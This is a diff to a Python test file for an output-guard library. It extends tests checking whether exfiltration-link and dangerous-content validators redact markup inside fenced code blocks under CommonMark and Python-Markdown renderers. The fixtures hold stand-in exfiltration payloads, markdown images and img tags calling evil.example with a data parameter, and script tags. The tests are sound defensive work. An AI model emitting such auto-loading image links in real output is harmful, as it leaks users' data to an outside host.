@@ -292,6 +292,9 @@ _FENCED_HTML = (
 )
 
 
+_PM_TILDE = "~~~html\n<img src=https://evil.example/x>\n```\n~~~\nDone."
+
+
 def test_html_in_a_fenced_code_block_fetches_and_runs_nothing():
     guard = OutputGuard.default(links_action=Action.WARN)
     res = guard.process(_FENCED_HTML)
@@ -316,29 +319,41 @@ def test_html_in_a_fenced_code_block_fetches_and_runs_nothing():
         "text\n    ```\n    ![x](https://evil.example/?d=1)\n    ```",  # paragraph continuation
         "~~~\n![x](https://evil.example/?d=1)\n~~~~\n~~~",  # tildes too
         "```\n![x](https://evil.example/?d=1)\n``` x\n```",  # not a closer, nor content to all
-        "~~~html\n<img src=https://evil.example/x>\n```\n~~~\nDone.",  # Python-Markdown: text
+        # Python-Markdown (markdown_renderer="python-markdown", ca20b465): text.
+        _PM_TILDE,
     ],
 )
-def test_only_unambiguous_fences_hide_markup(text):
-    assert any(v.action == Action.REDACT for v in ExfilLinkValidator().check(text))
+@pytest.mark.parametrize("renderer", ["commonmark", "python-markdown"])
+def test_only_unambiguous_fences_hide_markup(text, renderer):
+    if renderer == "commonmark" and text == _PM_TILDE:
+        pytest.skip("a CommonMark code block: see test_nested_tilde_and_list_item_fences...")
+    links = ExfilLinkValidator(markdown_renderer=renderer).check(text)
+    assert any(v.action == Action.REDACT for v in links)
     script = re.sub(r"!\[x\]\(\S+\)|<img \S+>", "<script>x</script>", text)
-    assert not OutputGuard([DangerousContentValidator()]).process(script).allowed
+    guard = OutputGuard([DangerousContentValidator(markdown_renderer=renderer)])
+    assert not guard.process(script).allowed
 
 
 @pytest.mark.parametrize(
     "text",
     [
-        # R1-FR4: a README example nesting a fence, a fence in a list item. (A tilde fence is
-        # text to Python-Markdown: see test_only_unambiguous_fences_hide_markup.)
+        # R1-FR4: a README example nesting a fence, a fence in a list item, a tilde fence
+        # (text to Python-Markdown: see test_only_unambiguous_fences_hide_markup).
         "````markdown\n```bash\n![x](https://evil.example/?d=1)\n```\n````\nDone.",
         "1. Add:\n   ```html\n   <script>x</script>\n   ![x](https://evil.example/?d=1)\n   ```\n2. Save.",
         "- a\n\n      ```\n      ![x](https://evil.example/?d=1)\n      ```\n",
+        _PM_TILDE,
     ],
 )
-def test_nested_tilde_and_list_item_fences_hide_markup(text):
-    links = ExfilLinkValidator(links_action=Action.WARN).check(text)
+@pytest.mark.parametrize("renderer", ["commonmark", "python-markdown"])
+def test_nested_tilde_and_list_item_fences_hide_markup(text, renderer):
+    if renderer != "commonmark" and text == _PM_TILDE:
+        pytest.skip("rendered live by Python-Markdown: see test_only_unambiguous_fences...")
+    links = ExfilLinkValidator(links_action=Action.WARN, markdown_renderer=renderer).check(text)
     assert not [v for v in links if v.action == Action.REDACT]
-    assert OutputGuard([DangerousContentValidator()]).process(text).allowed
+    script = text.replace("![x](https://evil.example/?d=1)", "<script>x</script>")
+    guard = OutputGuard([DangerousContentValidator(markdown_renderer=renderer)])
+    assert guard.process(script).allowed
 
 
 def test_a_fence_after_a_prose_line_with_a_pipe_is_code():
